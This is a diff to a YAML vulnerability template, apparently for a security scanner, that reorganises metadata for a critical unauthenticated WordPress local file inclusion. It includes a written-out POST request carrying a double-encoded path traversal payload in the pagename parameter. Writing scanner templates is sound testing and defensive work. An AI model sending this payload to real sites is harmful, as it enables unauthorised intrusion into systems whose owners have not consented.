@@ -17,7 +17,6 @@ info:
   targets:
     - wordpress
   cve: CVE-2026-87902
-  cwe: CWE-98
   cvss:
     score: 9.2
     severity: critical
@@ -45,6 +44,7 @@ info:
 vulnerabilities:
   - id: page_template_lfi
     name: "Local PHP file inclusion via pagename traversal"
+    cwe: CWE-98
     description: |
       A double-encoded traversal in the pagename query variable escapes the theme's
       page-templates/ directory and reaches the WordPress root, so wp-links-opml.php
@@ -52,6 +52,8 @@ vulnerabilities:
     endpoint: /
     method: POST
     param: pagename
+    location: query
+    auth_required: false
     request: |
       POST /?page_id=4&pagename=templates%252F%252E%252E%252F%252E%252E%252F%252E%252E%252F%252E%252E%252Fwp-links-opml HTTP/1.1
       Host: {{Hostname}}
